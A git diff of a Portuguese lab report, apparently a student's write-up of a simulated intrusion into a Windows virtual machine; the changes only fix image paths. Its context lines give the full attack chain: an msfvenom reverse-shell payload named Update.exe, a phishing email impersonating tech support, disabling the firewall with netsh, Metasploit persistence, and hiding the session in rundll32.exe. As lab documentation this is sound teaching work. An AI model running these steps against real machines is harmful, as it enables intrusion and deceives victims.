@@ -42,11 +42,11 @@ Como máquina atacante foi utilizada uma máquina virtual com instalação do Ka
 
 1. Inicialmente foram realizados testes de scanner com o host alvo utilizando Nmap, mas devido ao firewall ativo na máquina Windows nenhum resultado relevante foi encontrado.
 
-![Print de Nmap](/images/print1.png)
+![Print de Nmap](images/print1.png)
 
-![print2.png](/images/print2.png)
+![print2.png](images/print2.png)
 
-![print3.png](/images/print3.png)
+![print3.png](images/print3.png)
 
 2. A partir disso, foi criado um payload que atuaria como Backdoor para criar a conexão entre a máquina Windows (vítima) e a máquina Linux (atacante). Usando o `msfconsole`, foi executado o comando:
    `msfvenom -p windows/meterpreter/reverse_tcp -a x86 platform windows -f exe LHOST=192.168.XX.XXX LPORT=4444 -o Update.exe`
@@ -65,9 +65,9 @@ Como máquina atacante foi utilizada uma máquina virtual com instalação do Ka
 
 5. Foi simulado um envio de email se passando pelo Suporte Técnico da empresa da vítima fictícia. No conteúdo do email foi encaminhado o link `http://192.168.XX.XXX/Update.exe` e a orientação de que o arquivo deveria ser baixado e executado para que fossem feitas atualizações importantes no sistema.
    Uma vez aberto o arquivo, a sessão foi criada entre vítima e atacante a partir da porta 4444.
-![print4.png](/images/print4.png)
+![print4.png](images/print4.png)
 
-![print5.png](/images/print5.png)
+![print5.png](images/print5.png)
 
 6. Dentro do Meterpreter conectado à máquina Windows, houve tentativa de desativar o firewall por meio do comando `run post/windows/manage/killfw`, mas a resposta do servidor foi de que não havia processos válidos. 
    Nesse caso, foi abordada outra via: acessar diretamente o shell da máquina invadida e executar o comando `netsh firewall set opmode disable`. Após tê-lo feito, o firewall da vítima ficou desabilitado.
@@ -78,19 +78,19 @@ Como máquina atacante foi utilizada uma máquina virtual com instalação do Ka
    Usando o comando `search persistence platform:Windows` se localizou o exploit `exploit/windows/persistence/service`. Usando tal exploit, foi configurado o parâmetro LHOST apontando para a máquina atacante e, ao executá-lo, o resultado foi positivo.
    Observação: talvez por já ter executado o comando outras vezes, o exploit de persistence criou 3 sessões de uma vez, conforme pode ser observado no print. Para ter de manejar menos sessões, as excedentes foram excluídas usando o comando `sessions -k <ID>`
 
-![print7.jpeg](/images/print7.jpeg)
+![print7.jpeg](images/print7.jpeg)
 
-![print8.jpeg](/images/print8.jpeg)
+![print8.jpeg](images/print8.jpeg)
 
 8. Depois, foi retomada a sessão do meterpreter usando o comando `sessions -i <ID da sessão>` e a sessão invasora foi disfarçada como uma sessão legítima do rundll32.exe usando o comando `migrate [PID]`.
 9. Para testar a persistência da invasão, a máquina virtual Windows foi reiniciada diretamente, como o usuário padrão faria. No print abaixo é possível ver o momento em que a sessão invasora é encerrada por um momento (no trecho `session 1 closed. Reason: Died`, assim como `session 2...`), mas depois é reestabelecida, permitindo novo acesso à máquina.
    Observação: novamente, foram geradas sessões excedentes que depois foram extintas.
 
-![print9.png](/images/print9.png)
+![print9.png](images/print9.png)
 
 10.  Ao verificar como se encontra o processo, é possível ver que mesmo reiniciando a máquina, a sessão maliciosa permanece disfarçada como rundll32.exe.
 
-![print10.png](/images/print10.png)
+![print10.png](images/print10.png)
 
 # 5. Resultados
 
